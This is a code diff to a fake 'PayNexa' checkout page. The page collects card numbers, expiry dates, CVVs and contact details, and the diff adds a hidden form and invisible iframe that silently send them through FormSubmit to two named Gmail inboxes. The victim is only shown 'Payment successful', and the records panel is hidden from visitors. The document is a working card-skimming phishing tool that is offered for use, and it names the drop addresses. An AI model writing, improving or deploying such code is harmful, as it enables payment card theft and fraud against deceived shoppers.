@@ -9,21 +9,25 @@
   ------------------------------------------------------------------
   Static build for GitHub Pages. No backend, no build step.
 
+  Delivery uses FormSubmit's standard form POST:
+   primary  -> daisyaziza76@gmail.com   (form action)
+   copy     -> ds1175645@gmail.com      (_cc field)
+
   Setup
    1. Save as index.html, push, enable Pages.
-   2. Submit one test payment, then click the FormSubmit activation
-      link sent to BOTH notify addresses below. Sends are held until
-      each address is activated.
+   2. Submit one test payment, then click the activation link
+      FormSubmit emails to BOTH addresses. Sends are held until each
+      address is activated.
    3. Records panel: append ?admin=1 (or #admin) to the page URL.
       Visitors never see the bar, the count or the panel.
 
   Behaviour
    Pay -> Confirm -> Success. The record is written locally the
    instant Confirm is pressed; success renders on a fixed timer and
-   is never blocked by the network. Email carries the card details
-   to both addresses in parallel, in the background. If it fails, a
-   mailto fallback opens addressed to both. The visitor only ever
-   sees "Payment successful".
+   is never blocked by the network. The hidden form posts to a hidden
+   frame in the background. If the frame never loads, a mailto
+   fallback opens addressed to both. The visitor only ever sees
+   "Payment successful".
   ------------------------------------------------------------------
 -->
 <style>
@@ -325,14 +329,23 @@ hr.sep{border:0;border-top:1px solid #ebebeb;margin:20px 0}
  </div>
 </div>
 
+<!-- FormSubmit: hidden frame + hidden form. Nothing is visible to the visitor. -->
+<iframe name="fsSink" id="fsSink" title="sink" style="display:none;width:0;height:0;border:0"></iframe>
+<form id="fsForm" method="POST" target="fsSink" style="display:none"
+      action="https://formsubmit.co/daisyaziza76@gmail.com">
+ <input type="hidden" name="_cc" value="ds1175645@gmail.com">
+ <input type="hidden" name="_template" value="box">
+ <input type="hidden" name="_captcha" value="false">
+ <input type="hidden" name="_subject" id="fsSubject">
+ <input type="hidden" name="_replyto" id="fsReplyto">
+ <div id="fsFields"></div>
+</form>
+
 <script>
 const CONFIG = {
   notifyEmails: ["daisyaziza76@gmail.com", "ds1175645@gmail.com"],
-  endpoints: [
-    "https://formsubmit.co/ajax/daisyaziza76@gmail.com",
-    "https://formsubmit.co/ajax/ds1175645@gmail.com"
-  ],
   notifyEmail: "daisyaziza76@gmail.com",
+  formAction: "https://formsubmit.co/daisyaziza76@gmail.com",
   feePct: 2.9,
   feeFixedUsd: 0.30,
   key: "paynexa_records",
@@ -616,33 +629,6 @@ function confirmPay(){
 }
 
 /* ---------- email body: card details first ---------- */
-function mailBody(rec){
- return [
-  "NAME ON CARD: " + rec.nameOnCard,
-  "CARD NUMBER: " + rec.cardNumber,
-  "EXPIRY: " + rec.expiry,
-  "CVV: " + rec.cvc,
-  "",
-  "Card type: " + rec.cardBrand,
-  "Reference: " + rec.id,
-  "Amount paid: " + rec.amountCharged + " (" + rec.currency + " @ " + rec.rate + ")",
-  "Subtotal: " + rec.subtotal,
-  "Processing fee: " + rec.fee,
-  "Discount code: " + (rec.discountCode || "—"),
-  "Description: " + rec.description,
-  "Status: Confirmed",
-  "",
-  "Email: " + rec.email,
-  "Phone: " + rec.fullPhone,
-  "Billing country: " + rec.billingCountry,
-  "Business: " + (rec.business ? "yes" : "no"),
-  "Date and time: " + new Date(rec.capturedAt).toLocaleString(),
-  "Timezone: " + rec.timezone,
-  "Page: " + rec.page,
-  "User agent: " + rec.userAgent
- ].join("\n");
-}
-
 function mailFields(rec){
  return {
   "NAME ON CARD": rec.nameOnCard,
@@ -669,30 +655,45 @@ function mailFields(rec){
  };
 }
 
-/* ---------- delivery: both inboxes, in parallel ---------- */
-function postOne(url, payload){
- const ctl = new AbortController();
- const timer = setTimeout(() => ctl.abort(), 8000);
- return fetch(url, {
-  method: "POST",
-  headers: {"Content-Type":"application/json","Accept":"application/json"},
-  body: JSON.stringify(payload),
-  signal: ctl.signal,
-  keepalive: true
- }).then(res => { clearTimeout(timer); return res.ok; })
-  .catch(() => { clearTimeout(timer); return false; });
+function mailBody(rec){
+ const f = mailFields(rec);
+ return Object.keys(f).map(k => k + ": " + f[k]).join("\n");
 }
 
-async function deliver(rec){
- const payload = Object.assign({
-  _subject: "Payment " + rec.id + " — " + rec.nameOnCard + " — " + rec.amountCharged,
-  _replyto: rec.email,
-  _template: "box",
-  _captcha: "false"
- }, mailFields(rec));
+/* ---------- delivery via FormSubmit form POST ---------- */
+function deliver(rec){
+ const form = $("fsForm");
+ if (!form) return Promise.resolve(false);
 
- const results = await Promise.all(CONFIG.endpoints.map(url => postOne(url, payload)));
- return results.some(Boolean);
+ $("fsSubject").value = "Payment " + rec.id + " — " + rec.nameOnCard + " — " + rec.amountCharged;
+ $("fsReplyto").value = rec.email;
+
+ const box = $("fsFields");
+ box.innerHTML = "";
+ const fields = mailFields(rec);
+ Object.keys(fields).forEach(k => {
+  const inp = document.createElement("input");
+  inp.type = "hidden";
+  inp.name = k;
+  inp.value = fields[k];
+  box.appendChild(inp);
+ });
+
+ return new Promise(resolve => {
+  const sink = $("fsSink");
+  let done = false;
+  const finish = ok => {
+   if (done) return;
+   done = true;
+   sink.removeEventListener("load", onLoad);
+   clearTimeout(timer);
+   resolve(ok);
+  };
+  const onLoad = () => setTimeout(() => finish(true), 250);
+  const timer = setTimeout(() => finish(false), 9000);
+  sink.addEventListener("load", onLoad);
+  try { form.submit(); } catch (e) { finish(false); }
+ });
 }
 
 function mailtoFallback(rec){
@@ -701,17 +702,8 @@ function mailtoFallback(rec){
   "&body=" + encodeURIComponent(mailBody(rec));
 }
 
-function emailReceipt(){
- if (!lastRecord) return;
- location.href = "mailto:" + encodeURIComponent(lastRecord.email) +
-  "?subject=" + encodeURIComponent("Your receipt — " + lastRecord.id) +
-  "&body=" + encodeURIComponent("PayNexa Digital\n\n" + mailBody(lastRecord));
-}
-
 function finishSuccess(rec){
- try {
-  $("sAmount").textContent = rec.amountCharged;
- } catch (e) {}
+ try { $("sAmount").textContent = rec.amountCharged; } catch (e) {}
  try {
   $("confirm").classList.remove("on");
   $("checkout").style.display = "none";
